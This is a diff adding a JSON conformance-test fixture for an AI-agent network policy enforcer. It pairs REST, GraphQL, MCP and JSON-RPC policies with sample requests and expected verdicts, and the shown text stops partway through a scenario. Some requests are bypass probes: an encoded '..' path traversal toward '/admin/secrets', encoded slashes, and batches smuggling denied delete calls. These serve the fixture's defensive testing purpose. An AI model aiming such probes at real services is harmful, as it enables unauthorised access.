@@ -1,0 +1,1095 @@
+{
+  "upstreamRepo": "https://github.com/ai-openshell/openshell",
+  "upstreamRev": "66bc6f56e4aaa73902925c3eb07178f7d7c55566",
+  "scenarios": [
+    {
+      "id": "rest_readonly_preset_allows_get",
+      "upstreamSource": "ported_opa_a.rs / expected.json [opa.rs L7_TEST_DATA :: l7_readonly_preset_allows_get]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  readonly_api:\n    name: readonly_api\n    endpoints:\n      - host: api.readonly.com\n        port: 8080\n        protocol: rest\n        enforcement: enforce\n        access: read-only\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://api.readonly.com:8080/anything",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_readonly_preset_denies_post",
+      "upstreamSource": "ported_opa_a.rs / expected.json [opa.rs L7_TEST_DATA :: l7_readonly_preset_denies_post]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  readonly_api:\n    name: readonly_api\n    endpoints:\n      - host: api.readonly.com\n        port: 8080\n        protocol: rest\n        enforcement: enforce\n        access: read-only\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.readonly.com:8080/anything",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"action\":\"write\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_readwrite_preset_allows_post",
+      "upstreamSource": "ported_opa_b.rs / expected.json [L7 deny rules :: l7_deny_rule_allows_same_method_different_path]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  github_api:\n    name: github_api\n    endpoints:\n      - host: api.github.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: read-write\n        deny_rules:\n          - method: POST\n            path: \"/repos/*/pulls/*/reviews\"\n          - method: PUT\n            path: \"/repos/*/branches/*/protection\"\n          - method: \"*\"\n            path: \"/repos/*/rulesets\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.github.com/repos/myorg/issues",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"title\":\"Issue\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_full_preset_allows_delete",
+      "upstreamSource": "ported_opa_a.rs / expected.json [opa.rs L7_TEST_DATA :: l7_full_preset_allows_everything/DELETE]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  full_api:\n    name: full_api\n    endpoints:\n      - host: api.full.com\n        port: 8080\n        protocol: rest\n        enforcement: enforce\n        access: full\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "DELETE",
+        "url": "https://api.full.com:8080/any/path",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_explicit_allow_rule_matches",
+      "upstreamSource": "scenarios.rs / expected.json [REST :: POST to issues]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  api:\n    name: api\n    endpoints:\n      - host: api.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        rules:\n          - allow: { method: GET, path: \"/repos/**\" }\n          - allow: { method: POST, path: \"/repos/*/*/issues\" }\n          - allow: { method: GET, path: \"/files/report**\" }\n        deny_rules:\n          - { method: \"*\", path: \"/repos/*/*/hooks/**\" }\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.example.com/repos/nvidia/openshell/issues",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"title\":\"Conformance test\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_deny_rule_overrides_allow",
+      "upstreamSource": "scenarios.rs / expected.json [REST :: deny rule on hooks]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  api:\n    name: api\n    endpoints:\n      - host: api.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        rules:\n          - allow: { method: GET, path: \"/repos/**\" }\n          - allow: { method: POST, path: \"/repos/*/*/issues\" }\n        deny_rules:\n          - { method: \"*\", path: \"/repos/*/*/hooks/**\" }\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://api.example.com/repos/nvidia/openshell/hooks/1",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_query_allow_all_values_match",
+      "upstreamSource": "ported_phase4.rs / expected.json [opa.rs L7_TEST_DATA query_api :: l7_query_glob_allows_matching_duplicate_values]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  query_api:\n    name: query_api\n    endpoints:\n      - host: api.query.com\n        port: 8080\n        protocol: rest\n        enforcement: enforce\n        rules:\n          - allow:\n              method: GET\n              path: \"/download\"\n              query:\n                tag: \"foo-*\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://api.query.com:8080/download?tag=foo-a&tag=foo-b&extra=ignored",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_query_allow_rejects_mismatched_duplicate",
+      "upstreamSource": "ported_phase4.rs / expected.json [opa.rs L7_TEST_DATA query_api :: l7_query_glob_denies_on_mismatched_duplicate_value]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  query_api:\n    name: query_api\n    endpoints:\n      - host: api.query.com\n        port: 8080\n        protocol: rest\n        enforcement: enforce\n        rules:\n          - allow:\n              method: GET\n              path: \"/download\"\n              query:\n                tag: \"foo-*\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://api.query.com:8080/download?tag=foo-a&tag=evil",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_query_deny_any_value_matches_blocks",
+      "upstreamSource": "ported_phase4.rs / expected.json [opa.rs L7_DENY_TEST_DATA deny_with_query :: l7_deny_rule_with_query_blocks_when_any_value_matches]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  deny_with_query:\n    name: deny_with_query\n    endpoints:\n      - host: api.restricted.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n        deny_rules:\n          - method: POST\n            path: \"/admin/**\"\n            query:\n              force: \"true\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.restricted.com/admin/settings?force=false&force=true",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_encoded_slash_denied_when_disabled",
+      "upstreamSource": "ported_phase2.rs / expected.json [relay.rs encoded slash scoping :: route_selected_encoded_slash_optin_does_not_leak_to_other_endpoints]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  route_api:\n    name: route_api\n    endpoints:\n      - host: gateway.example.test\n        port: 443\n        path: \"/repos/**\"\n        protocol: rest\n        enforcement: enforce\n        allow_encoded_slash: true\n        rules:\n          - allow:\n              method: GET\n              path: \"/repos/**\"\n      - host: gateway.example.test\n        port: 443\n        path: \"/admin/**\"\n        protocol: rest\n        enforcement: enforce\n        allow_encoded_slash: false\n        rules:\n          - allow:\n              method: GET\n              path: \"/admin/**\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://gateway.example.test/admin/x%2Fy",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "invalid_request_path",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_encoded_slash_allowed_when_opted_in",
+      "upstreamSource": "ported_phase2.rs / expected.json [relay.rs encoded slash scoping :: route_selected_encoded_slash_still_allowed_on_opted_in_endpoint]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  route_api:\n    name: route_api\n    endpoints:\n      - host: gateway.example.test\n        port: 443\n        path: \"/repos/**\"\n        protocol: rest\n        enforcement: enforce\n        allow_encoded_slash: true\n        rules:\n          - allow:\n              method: GET\n              path: \"/repos/**\"\n      - host: gateway.example.test\n        port: 443\n        path: \"/admin/**\"\n        protocol: rest\n        enforcement: enforce\n        allow_encoded_slash: false\n        rules:\n          - allow:\n              method: GET\n              path: \"/admin/**\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://gateway.example.test/repos/group%2Fproject",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "rest_path_traversal_dotdot_blocked",
+      "upstreamSource": "ported_phase1.rs / expected.json [route-selected grants :: grant_selection_uses_canonical_path_and_ignores_query_selector_text]",
+      "category": "rest",
+      "policyYaml": "version: 1\nnetwork_policies:\n  public_only:\n    name: public_only\n    endpoints:\n      - host: api.example.test\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        rules:\n          - allow:\n              method: GET\n              path: \"/public/**\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://api.example.test/public/%2e%2e/admin/secrets",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "graphql_query_allowed_by_field_rule",
+      "upstreamSource": "ported_opa_a.rs / expected.json [opa.rs L7_TEST_DATA :: l7_graphql_query_allowed_by_field_rule]",
+      "category": "graphql",
+      "policyYaml": "version: 1\nnetwork_policies:\n  graphql_api:\n    name: graphql_api\n    endpoints:\n      - host: api.graphql.com\n        port: 443\n        path: /graphql\n        protocol: graphql\n        enforcement: enforce\n        rules:\n          - allow:\n              operation_type: query\n              fields: [viewer, repository]\n          - allow:\n              operation_type: mutation\n              operation_name: \"Issue*\"\n              fields: [createIssue, deleteRepository]\n        deny_rules:\n          - operation_type: mutation\n            fields: [deleteRepository]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.graphql.com/graphql",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"operationName\":\"RepoLookup\",\"query\":\"query RepoLookup { repository { name } }\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "graphql_mutation_unlisted_field_denied",
+      "upstreamSource": "scenarios.rs / expected.json [GraphQL :: mutation with an unlisted field]",
+      "category": "graphql",
+      "policyYaml": "version: 1\nnetwork_policies:\n  github:\n    name: github\n    endpoints:\n      - host: api.github.com\n        port: 443\n        path: /graphql\n        protocol: graphql\n        enforcement: enforce\n        rules:\n          - allow:\n              operation_type: query\n          - allow:\n              operation_type: mutation\n              fields: [createIssue, commentOnIssue]\n          - allow:\n              operation_type: subscription\n              operation_name: \"Watch*\"\n        deny_rules:\n          - operation_type: mutation\n            fields: [deleteRepository]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.github.com/graphql",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"query\":\"mutation { createIssue { id } unknownField }\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "graphql_subscription_matching_name_allowed",
+      "upstreamSource": "scenarios.rs / expected.json [GraphQL :: subscription matching the name glob]",
+      "category": "graphql",
+      "policyYaml": "version: 1\nnetwork_policies:\n  github:\n    name: github\n    endpoints:\n      - host: api.github.com\n        port: 443\n        path: /graphql\n        protocol: graphql\n        enforcement: enforce\n        rules:\n          - allow:\n              operation_type: query\n          - allow:\n              operation_type: mutation\n              fields: [createIssue, commentOnIssue]\n          - allow:\n              operation_type: subscription\n              operation_name: \"Watch*\"\n        deny_rules:\n          - operation_type: mutation\n            fields: [deleteRepository]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.github.com/graphql",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"operationName\":\"WatchIssues\",\"query\":\"subscription WatchIssues { issueAdded { id } }\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "graphql_batch_deny_field_blocks_entire_batch",
+      "upstreamSource": "ported_opa_a.rs / expected.json [opa.rs L7_TEST_DATA :: l7_graphql_batch_denied_if_any_operation_unallowed]",
+      "category": "graphql",
+      "policyYaml": "version: 1\nnetwork_policies:\n  graphql_api:\n    name: graphql_api\n    endpoints:\n      - host: api.graphql.com\n        port: 443\n        path: /graphql\n        protocol: graphql\n        enforcement: enforce\n        rules:\n          - allow:\n              operation_type: query\n              fields: [viewer, repository]\n          - allow:\n              operation_type: mutation\n              operation_name: \"Issue*\"\n              fields: [createIssue, deleteRepository]\n        deny_rules:\n          - operation_type: mutation\n            fields: [deleteRepository]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.graphql.com/graphql",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "[{\"query\":\"query { viewer { login } }\"},{\"operationName\":\"IssueDelete\",\"query\":\"mutation IssueDelete { deleteRepository }\"}]",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "graphql_persisted_query_denied_by_default",
+      "upstreamSource": "ported_phase2.rs / expected.json [GraphQL persisted queries default to deny :: registered hash, mode deny]",
+      "category": "graphql",
+      "policyYaml": "version: 1\nnetwork_policies:\n  graphql_api:\n    name: graphql_api\n    endpoints:\n      - host: api.graphql.com\n        port: 443\n        path: /graphql\n        protocol: graphql\n        enforcement: enforce\n        persisted_queries: deny\n        rules:\n          - allow:\n              operation_type: query\n              fields: [viewer]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.graphql.com/graphql",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"operationName\":\"Viewer\",\"extensions\":{\"persistedQuery\":{\"version\":1,\"sha256Hash\":\"abc123\"}}}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "graphql_persisted_query_allowed_when_registered",
+      "upstreamSource": "ported_phase2.rs / expected.json [opa.rs GraphQL persisted queries :: l7_graphql_registered_hash_only_query_allowed]",
+      "category": "graphql",
+      "policyYaml": "version: 1\nnetwork_policies:\n  graphql_api:\n    name: graphql_api\n    endpoints:\n      - host: api.graphql.com\n        port: 443\n        path: /graphql\n        protocol: graphql\n        enforcement: enforce\n        persisted_queries: allow_registered\n        graphql_persisted_queries:\n          abc123:\n            operation_type: query\n            operation_name: Viewer\n            fields: [viewer]\n        rules:\n          - allow:\n              operation_type: query\n              fields: [viewer]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.graphql.com/graphql",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"operationName\":\"Viewer\",\"extensions\":{\"persistedQuery\":{\"version\":1,\"sha256Hash\":\"abc123\"}}}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_2025_03_26_batch_allowed",
+      "upstreamSource": "ported_phase2.rs / expected.json [relay.rs MCP 2025-03-26 batches enforce :: allowed]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mcp_api:\n    name: mcp_api\n    endpoints:\n      - host: mcp.example.test\n        port: 8000\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        mcp:\n          versions: [\"2025-03-26\"]\n        rules:\n          - allow:\n              method: tools/call\n              tool: read_status\n        deny_rules:\n          - method: tools/call\n            tool: delete_resource\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.example.test:8000/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2025-03-26"
+        },
+        "body": "[{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"read_status\",\"arguments\":{}}},{\"jsonrpc\":\"2.0\",\"id\":2,\"method\":\"tools/call\",\"params\":{\"name\":\"read_status\",\"arguments\":{}}}]",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_2025_03_26_batch_denied_member_blocked",
+      "upstreamSource": "ported_phase2.rs / expected.json [relay.rs MCP 2025-03-26 batches enforce :: deny last]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mcp_api:\n    name: mcp_api\n    endpoints:\n      - host: mcp.example.test\n        port: 8000\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        mcp:\n          versions: [\"2025-03-26\"]\n        rules:\n          - allow:\n              method: tools/call\n              tool: read_status\n        deny_rules:\n          - method: tools/call\n            tool: delete_resource\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.example.test:8000/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2025-03-26"
+        },
+        "body": "[{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"read_status\",\"arguments\":{}}},{\"jsonrpc\":\"2.0\",\"id\":2,\"method\":\"tools/call\",\"params\":{\"name\":\"delete_resource\",\"arguments\":{}}}]",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_2025_11_25_non_batch_rejects_array",
+      "upstreamSource": "ported_phase2.rs / expected.json [relay.rs MCP rewrites 2025-11-25]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mcp_api:\n    name: mcp_api\n    endpoints:\n      - host: mcp.example.test\n        port: 8000\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        mcp:\n          versions: [\"2025-11-25\"]\n        rules:\n          - allow:\n              method: tools/call\n              tool: read_status\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.example.test:8000/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2025-11-25"
+        },
+        "body": "[{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"read_status\",\"arguments\":{}}}]",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_2026_07_28_sessionless_tool_allowed",
+      "upstreamSource": "ported_phase2.rs / expected.json [relay.rs MCP rewrites 2026-07-28 :: read_status]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mcp_api:\n    name: mcp_api\n    endpoints:\n      - host: mcp.example.test\n        port: 8000\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        mcp:\n          versions: [\"2026-07-28\"]\n        rules:\n          - allow:\n              method: tools/call\n              tool: read_status\n        deny_rules:\n          - method: tools/call\n            tool: delete_resource\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.example.test:8000/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2026-07-28",
+          "mcp-method": "tools/call",
+          "mcp-name": "read_status"
+        },
+        "body": "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"read_status\",\"arguments\":{},\"_meta\":{\"io.modelcontextprotocol/protocolVersion\":\"2026-07-28\",\"io.modelcontextprotocol/clientCapabilities\":{}}}}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_strict_tool_names_rejects_invalid_name",
+      "upstreamSource": "ported_phase2.rs / expected.json [opa.rs MCP strict tool names :: strict_tool_names default true]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mcp:\n    name: mcp\n    endpoints:\n      - host: mcp.example.com\n        port: 443\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        mcp:\n          versions: [\"2025-11-25\"]\n          strict_tool_names: true\n        rules:\n          - allow:\n              method: tools/call\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.example.com/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2025-11-25"
+        },
+        "body": "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"org/invalid tool\",\"arguments\":{}}}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_strict_tool_names_opt_out_allows_name",
+      "upstreamSource": "ported_phase2.rs / expected.json [opa.rs MCP strict tool names :: l7_endpoint_config_preserves_mcp_strict_tool_names_opt_out]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mcp:\n    name: mcp\n    endpoints:\n      - host: mcp.example.com\n        port: 443\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        mcp:\n          versions: [\"2025-11-25\", \"2025-03-26\"]\n          strict_tool_names: false\n        rules:\n          - allow:\n              method: tools/call\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.example.com/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2025-11-25"
+        },
+        "body": "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"org/custom tool\",\"arguments\":{}}}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_allow_all_known_methods_allows_tools_list",
+      "upstreamSource": "ported_phase3.rs / expected.json [MCP, JSON-RPC, and REST paths :: MCP tools/list]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mixed:\n    name: mixed\n    endpoints:\n      - host: mcp.reasons.test\n        port: 8000\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        mcp:\n          allow_all_known_mcp_methods: true\n        rules:\n          - allow:\n              tool: read_status\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.reasons.test:8000/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2025-11-25"
+        },
+        "body": "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/list\",\"params\":{}}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "mcp_tools_call_deny_rule_overrides_glob_allow",
+      "upstreamSource": "scenarios.rs / expected.json [MCP :: tool deny rule]",
+      "category": "mcp",
+      "policyYaml": "version: 1\nnetwork_policies:\n  mcp:\n    name: mcp\n    endpoints:\n      - host: mcp.example.com\n        port: 443\n        path: /mcp\n        protocol: mcp\n        enforcement: enforce\n        rules:\n          - allow: { method: initialize }\n          - allow: { method: tools/list }\n          - allow: { method: tools/call, tool: \"github.*\" }\n        deny_rules:\n          - { method: tools/call, tool: github.delete_repo }\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://mcp.example.com/mcp",
+        "headers": {
+          "content-type": "application/json",
+          "mcp-protocol-version": "2025-11-25"
+        },
+        "body": "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"github.delete_repo\",\"arguments\":{}}}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "jsonrpc_listed_method_allowed",
+      "upstreamSource": "scenarios.rs / expected.json [JSON-RPC :: listed method]",
+      "category": "json-rpc",
+      "policyYaml": "version: 1\nnetwork_policies:\n  rpc:\n    name: rpc\n    endpoints:\n      - host: rpc.example.com\n        port: 443\n        path: /rpc\n        protocol: json-rpc\n        enforcement: enforce\n        rules:\n          - allow: { method: eth_call }\n          - allow: { method: eth_blockNumber }\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://rpc.example.com/rpc",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"eth_call\",\"params\":[]}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "jsonrpc_unlisted_method_denied",
+      "upstreamSource": "scenarios.rs / expected.json [JSON-RPC :: unlisted method]",
+      "category": "json-rpc",
+      "policyYaml": "version: 1\nnetwork_policies:\n  rpc:\n    name: rpc\n    endpoints:\n      - host: rpc.example.com\n        port: 443\n        path: /rpc\n        protocol: json-rpc\n        enforcement: enforce\n        rules:\n          - allow: { method: eth_call }\n          - allow: { method: eth_blockNumber }\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://rpc.example.com/rpc",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"eth_sendTransaction\",\"params\":[]}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "jsonrpc_deny_rule_blocks_method",
+      "upstreamSource": "ported_relay.rs / expected.json [relay.rs JSON-RPC batch :: reports.delete]",
+      "category": "json-rpc",
